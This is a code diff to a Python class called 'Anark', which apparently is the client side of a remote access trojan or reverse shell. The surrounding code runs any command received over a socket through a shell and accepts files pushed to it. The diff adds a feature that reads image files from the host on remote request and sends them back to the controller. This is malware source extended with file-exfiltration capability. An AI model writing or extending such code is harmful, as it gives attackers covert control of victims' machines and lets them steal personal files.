@@ -96,9 +96,33 @@ class Anark:
                     else:
                         self.sock.send(b"0")
 
-                except:
+                except Exception:
                     break
         file.close()
+
+    def view_img(self, request):
+        match = re.search(r'-i\s*("[^"]+"|\S+)\s*', request)
+        try:
+            img = match.group(1).lstrip('"').rstrip('"')
+
+        except Exception:
+            return
+
+        if not os.path.isfile(img):
+            self.sock.send(b"1")
+            return
+
+        if not re.search(r'.jpg|.jpeg|.png|.webp$', img):
+            self.sock.send(b"1")
+            return
+
+        self.sock.send(b"0")
+        sleep(0.25)
+
+        file = open(img, 'rb')
+        data = file.read()
+        file.close()
+        self.send_data(data)
 
     def shell(self):
         user = getpass.getuser()
@@ -145,6 +169,9 @@ class Anark:
                     dst = match.group(2).lstrip('"').rstrip('"')
 
                 self.recv_file(dst)
+
+            elif re.match(r'^img', request):
+                self.view_img(request)
 
             else:
                 out = Popen(request, shell=PIPE, stdin=PIPE, stdout=PIPE,
